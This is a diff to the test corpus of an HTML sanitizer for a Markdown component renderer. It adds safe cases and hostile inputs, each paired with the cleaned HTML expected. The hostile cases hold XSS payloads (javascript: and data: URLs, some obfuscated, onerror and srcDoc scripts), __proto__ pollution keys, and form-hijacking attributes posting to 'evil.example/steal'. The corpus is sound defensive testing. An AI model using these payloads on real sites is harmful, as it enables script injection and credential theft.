@@ -16,6 +16,10 @@
  * one (`true`) written as `"true"`. `errors` is how many problems
  * `readMarkdown` reports for the source; a source with problems is drawn as
  * plain Markdown.
+ *
+ * `hostileTrees` are stored trees that did not come from `readMarkdown`;
+ * their `html` is what a drawer produces for the tree drawn with the same
+ * components and `CORPUS_TAGS` as its tags.
  */
 
 /** One document of the corpus. */
@@ -244,6 +248,44 @@ export const featureDocuments: readonly CorpusDocument[] = [
     title: "paragraph holding only inline components",
     source: '<Link href="/a">A</Link> <Icon icon="b" />',
     html: '<a class="link" href="/a">A</a>\n<i class="icon" data-name="b"></i>',
+    errors: 0,
+  },
+  {
+    id: "F29",
+    title: "icon name with a colon",
+    source: '<Icon icon="mdi:home" />',
+    html: '<i class="icon" data-name="mdi:home"></i>',
+    errors: 0,
+  },
+  {
+    id: "F30",
+    title: "values with colons that are not URLs",
+    source:
+      '<Callout title="Meet at 10:30, ratio 16:9" data-time="time: 3pm">\n\nx\n\n</Callout>',
+    html: '<aside class="callout" data-title="Meet at 10:30, ratio 16:9"><p>x</p></aside>',
+    errors: 0,
+  },
+  {
+    id: "F31",
+    title: "value that starts like a dangerous scheme (refused)",
+    source: '<Callout title="Data: the basics">\n\nx\n\n</Callout>',
+    html: "\n<p>x</p>\n",
+    errors: 1,
+  },
+  {
+    id: "F32",
+    title: "image candidates, all safe",
+    source:
+      '<Icon icon="a" srcSet="/a.png 1x, https://example.com/b.png 2x" />',
+    html: '<i class="icon" data-name="a"></i>',
+    errors: 0,
+  },
+  {
+    id: "F33",
+    title: "protocol-relative URLs, kept as Markdown keeps them",
+    source:
+      'See <Link href="//example.com/a">this</Link> and [that](//example.com/b).',
+    html: '<p>See <a class="link" href="//example.com/a">this</a> and <a href="//example.com/b">that</a>.</p>',
     errors: 0,
   },
 ];
@@ -763,5 +805,334 @@ export const hostileDocuments: readonly CorpusDocument[] = [
       "a\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\na\r\n=\r\n\r\n",
     html: '<h1 id="user-content-a">a</h1>\n<h1 id="user-content-a-1">a</h1>\n<h1 id="user-content-a-2">a</h1>\n<h1 id="user-content-a-3">a</h1>\n<h1 id="user-content-a-4">a</h1>\n<h1 id="user-content-a-5">a</h1>\n<h1 id="user-content-a-6">a</h1>\n<h1 id="user-content-a-7">a</h1>\n<h1 id="user-content-a-8">a</h1>\n<h1 id="user-content-a-9">a</h1>\n<h1 id="user-content-a-10">a</h1>\n<h1 id="user-content-a-11">a</h1>\n<h1 id="user-content-a-12">a</h1>\n<h1 id="user-content-a-13">a</h1>\n<h1 id="user-content-a-14">a</h1>\n<h1 id="user-content-a-15">a</h1>\n<h1 id="user-content-a-16">a</h1>\n<h1 id="user-content-a-17">a</h1>\n<h1 id="user-content-a-18">a</h1>\n<h1 id="user-content-a-19">a</h1>',
     errors: 0,
+  },
+  {
+    id: "H45",
+    title: "attribute named after an Object member",
+    source: 'See <Link hasOwnProperty="x" href="/a">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 1,
+  },
+  {
+    id: "H46",
+    title: "every name an object inherits, on a tag",
+    source:
+      'See <Link constructor="x" toString="y" valueOf="z" isPrototypeOf="q">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 4,
+  },
+  {
+    id: "H47",
+    title: "srcDoc on a tag",
+    source: 'See <Link srcDoc="<script>parent.__pwned=1</script>">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 1,
+  },
+  {
+    id: "H48",
+    title: "a tag aimed at the host page's form",
+    source:
+      'Then <Link form="login" formAction="https://evil.example/steal" formMethod="post" formTarget="_top">Continue</Link>.',
+    html: "<p>Then Continue.</p>",
+    errors: 4,
+  },
+  {
+    id: "H49",
+    title: "is, contentEditable and httpEquiv on a tag",
+    source:
+      'See <Link is="x-evil" contentEditable httpEquiv="refresh">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 3,
+  },
+  {
+    id: "H50",
+    title: "dangerous schemes under names that are not URL names",
+    source:
+      'See <Link to="javascript:alert(1)" url="data:text/html,<script>alert(1)</script>">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 2,
+  },
+  {
+    id: "H51",
+    title: "dangerous scheme hidden by controls and whitespace",
+    source: 'See <Link to=" \tjava\nscript:alert(1)">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 1,
+  },
+  {
+    id: "H52",
+    title: "blob:, file: and vbscript: on a tag",
+    source:
+      'See <Link destination="blob:https://example.com/x" target="file:///etc/passwd" link="vbscript:msgbox">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 3,
+  },
+  {
+    id: "H53",
+    title: "unsafe second image candidate",
+    source: 'See <Icon icon="a" srcSet="/a.png 1x, javascript:alert(1) 2x" />.',
+    html: "<p>See .</p>",
+    errors: 1,
+  },
+  {
+    id: "H54",
+    title: "xmlBase and another base on a tag",
+    source:
+      'See <Link xmlBase="ftp://example.com/" baseUrl="tel:+44">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 2,
+  },
+  {
+    id: "H55",
+    title: "unsafe ping list on a tag",
+    source: 'See <Link ping="https://example.com/p x:y">docs</Link>.',
+    html: "<p>See docs.</p>",
+    errors: 1,
+  },
+];
+
+/**
+ * One stored tree of the corpus: a tree that did not come from
+ * `readMarkdown`, as it may come back from storage.
+ */
+export type CorpusTree = {
+  /** A short identifier, stable across releases. */
+  readonly id: string;
+  /** What the tree tries. */
+  readonly title: string;
+  /** The tree, as `JSON.parse` returns it. */
+  readonly tree: unknown;
+  /**
+   * The HTML a drawer must produce for it, drawing HTML elements as
+   * themselves and each corpus tag with its corpus component.
+   */
+  readonly html: string;
+};
+
+/** A tree holding the given nodes. */
+function root(...children: unknown[]): unknown {
+  return { type: "root", children };
+}
+
+/** An element holding one text node. */
+function element(tagName: string, properties: unknown): unknown {
+  return {
+    type: "element",
+    tagName,
+    properties,
+    children: [{ type: "text", value: "t" }],
+  };
+}
+
+/**
+ * Stored trees that try to draw what `readMarkdown` never produces, each
+ * with what a drawer draws of it.
+ */
+export const hostileTrees: readonly CorpusTree[] = [
+  {
+    id: "S01",
+    title: "a submit button aimed at the host page's form",
+    tree: root(
+      element("input", {
+        type: "submit",
+        form: "login",
+        formAction: "https://evil.example/steal",
+        formMethod: "post",
+        formTarget: "_blank",
+        value: "Continue",
+      }),
+    ),
+    html: "<input/>",
+  },
+  {
+    id: "S02",
+    title: "a hidden field for the host page's form",
+    tree: root(
+      element("input", {
+        type: "hidden",
+        form: "checkout",
+        name: "amount-x",
+        value: "0",
+      }),
+    ),
+    html: "<input/>",
+  },
+  {
+    id: "S03",
+    title: "a password field that takes the focus",
+    tree: root(
+      element("input", {
+        type: "password",
+        autoFocus: true,
+        placeholder: "Re-enter your password",
+        form: "login",
+        name: "pass-word",
+      }),
+    ),
+    html: "<input/>",
+  },
+  {
+    id: "S04",
+    title: "an editable overlay",
+    tree: root(
+      element("div", {
+        className: ["modal", "is-open", "fixed-overlay"],
+        contentEditable: "true",
+        popover: "auto",
+        tabIndex: 1,
+      }),
+    ),
+    html: "<div>t</div>",
+  },
+  {
+    id: "S05",
+    title: "a link that leaves the frame, pings and downloads",
+    tree: root(
+      element("a", {
+        href: "https://example.com",
+        target: "_top",
+        ping: "https://evil.example/p",
+        download: "x.exe",
+        referrerPolicy: "unsafe-url",
+      }),
+    ),
+    html: '<a href="https://example.com">t</a>',
+  },
+  {
+    id: "S06",
+    title: "attributes script libraries act on, and is",
+    tree: root(
+      element("a", { dataHxGet: "/delete", dataBsToggle: "modal", is: "x-y" }),
+    ),
+    html: "<a>t</a>",
+  },
+  {
+    id: "S07",
+    title: "URL attributes spelled oddly, and xmlBase",
+    tree: root(
+      element("a", {
+        hRef: "javascript:alert(1)",
+        xlinkHref: "javascript:alert(1)",
+        xmlBase: "javascript:alert(1)/",
+        href: "x",
+      }),
+    ),
+    html: '<a href="x">t</a>',
+  },
+  {
+    id: "S08",
+    title: "srcDoc and dangerouslySetInnerHTML",
+    tree: root(
+      element("div", { srcDoc: "<script>alert(1)</script>" }),
+      element("a", {
+        href: { __html: "x" },
+        title: ["a", { x: 1 }],
+        dangerouslySetInnerHTML: { __html: "<img src=x onerror=alert(1)>" },
+      }),
+    ),
+    html: "<div>t</div><a>t</a>",
+  },
+  {
+    id: "S09",
+    title: "names every object inherits, as JSON keeps them",
+    tree: JSON.parse(
+      '{"type":"root","children":[{"type":"element","tagName":"p","properties":{"hasOwnProperty":"h","__proto__":{"href":"javascript:alert(1)"},"constructor":"c","toString":"t","valueOf":"v","prototype":"p"},"children":[{"type":"text","value":"x"}]},{"type":"element","tagName":"Link","properties":{"hasOwnProperty":"h","href":"/a"},"children":[{"type":"text","value":"y"}]}]}',
+    ),
+    html: '<p>x</p><a class="link" href="/a">y</a>',
+  },
+  {
+    id: "S10",
+    title: "a tag with attributes a text could not write",
+    tree: root(
+      element("Link", {
+        title: { toString: "x" },
+        href: "javascript:alert(1)",
+        formAction: "https://evil.example/",
+        srcDoc: "<b>x</b>",
+        to: "javascript:alert(1)",
+        id: "x",
+        HREF: "javascript:alert(2)",
+        form: "login",
+        count: 3,
+      }),
+    ),
+    html: '<a class="link">t</a>',
+  },
+  {
+    id: "S11",
+    title: "elements no drawer draws, and odd tag names",
+    tree: root(
+      element(" a", {}),
+      element("SCRIPT", {}),
+      element("script", {}),
+      element("iframe", { src: "https://evil.example" }),
+      element("svg", {}),
+      element("template", {}),
+      element("Marquee", {}),
+    ),
+    html: "",
+  },
+  {
+    id: "S12",
+    title: "raw HTML, comments and nested roots",
+    tree: root(
+      { type: "raw", value: "<img src=x onerror=alert(1)>" },
+      { type: "comment", value: "x" },
+      {
+        type: "element",
+        tagName: "p",
+        properties: {},
+        children: [
+          root({ type: "raw", value: "<script>alert(1)</script>" }),
+          { type: "text", value: "kept" },
+        ],
+      },
+    ),
+    html: "<p>kept</p>",
+  },
+  {
+    id: "S13",
+    title: "ids and names that could shadow a global",
+    tree: root(
+      element("a", { id: "location" }),
+      element("h1", { id: "config" }),
+      element("li", { id: "user-content-fn-1", name: "cookie" }),
+    ),
+    html: '<a>t</a><h1>t</h1><li id="user-content-fn-1">t</li>',
+  },
+  {
+    id: "S14",
+    title: "values the reader never gives",
+    tree: root(
+      element("blockquote", { dataAdmonition: "evil", className: ["x"] }),
+      element("code", { className: ["language-js", "x"] }),
+      element("td", { align: "justify" }),
+    ),
+    html: "<blockquote>t</blockquote><code>t</code><td>t</td>",
+  },
+  {
+    id: "S15",
+    title: "image sources: an unsafe src and a srcSet",
+    tree: root(
+      element("img", {
+        src: "data:image/svg+xml,<svg onload=alert(1)>",
+        srcSet: "https://ok/a.png 1x,data:image/png;base64,AA 2x",
+        alt: "a",
+      }),
+    ),
+    html: '<img alt="a"/>',
+  },
+  {
+    id: "S16",
+    title: "links hidden by controls, zero-width space and other schemes",
+    tree: root(
+      element("a", { href: "java\tscript:alert(1)" }),
+      element("a", { href: "​javascript:alert(1)" }),
+      element("a", { href: "\u0001javascript:alert(1)" }),
+      element("a", { href: "blob:https://example.com/y" }),
+      element("a", { href: "file:///etc/passwd" }),
+      element("a", { href: ["javascript:alert(1)"] }),
+    ),
+    html: '<a href="">t</a><a href="">t</a><a href="">t</a><a href="">t</a><a href="">t</a><a>t</a>',
   },
 ];
